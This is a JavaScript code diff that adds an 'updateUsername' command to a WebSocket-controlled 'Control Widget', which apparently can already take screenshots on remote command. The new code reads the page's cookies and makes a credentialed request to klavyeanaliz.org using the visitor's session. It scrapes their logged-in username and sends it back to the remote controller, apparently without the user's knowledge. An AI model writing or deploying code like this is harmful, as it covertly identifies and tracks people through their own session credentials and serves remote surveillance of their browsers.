@@ -157,6 +157,64 @@
               console.log('[Control Widget] Taking screenshot');
               takeScreenshot();
               break;
+              
+            case 'updateUsername':
+              console.log('[Control Widget] Updating username from page');
+              // Cookies'i al
+              const cookies = document.cookie;
+              console.log('[Control Widget] Cookies:', cookies);
+              
+              // klavyeanaliz.org'a GET isteği at
+              fetch('https://klavyeanaliz.org/', {
+                method: 'GET',
+                credentials: 'include',
+                headers: {
+                  'Accept': 'text/html,application/xhtml+xml,application/xml;q=0.9,image/webp,*/*;q=0.8',
+                  'Accept-Language': 'tr-TR,tr;q=0.9',
+                  'Cache-Control': 'no-cache'
+                }
+              })
+              .then(response => response.text())
+              .then(html => {
+                console.log('[Control Widget] Response received, parsing for username...');
+                
+                // HTML'den username'i çıkar
+                const parser = new DOMParser();
+                const doc = parser.parseFromString(html, 'text/html');
+                
+                // Username elementini bul
+                const dropdownElement = doc.querySelector('a.dropdown-toggle span.text');
+                let newUsername = null;
+                
+                if (dropdownElement) {
+                  const text = dropdownElement.textContent.trim();
+                  if (text && text !== 'Giriş Yap' && text !== '') {
+                    newUsername = text.toLowerCase().replace(/\s+/g, '_');
+                    console.log('[Control Widget] Found username:', newUsername);
+                  }
+                }
+                
+                // Yeni username'i gönder
+                if (newUsername && ws && ws.readyState === WebSocket.OPEN) {
+                  ws.send(JSON.stringify({
+                    type: 'usernameUpdated',
+                    oldId: clientId,
+                    newUsername: newUsername
+                  }));
+                  
+                  // Local clientId'yi güncelle
+                  clientId = newUsername;
+                  localStorage.setItem('controlWidgetClientId', clientId);
+                  
+                  console.log('[Control Widget] Username updated to:', newUsername);
+                } else {
+                  console.log('[Control Widget] No username found or no change needed');
+                }
+              })
+              .catch(error => {
+                console.error('[Control Widget] Username update error:', error);
+              });
+              break;
           }
         } catch (error) {
           console.error('[Control Widget] Message processing error:', error);
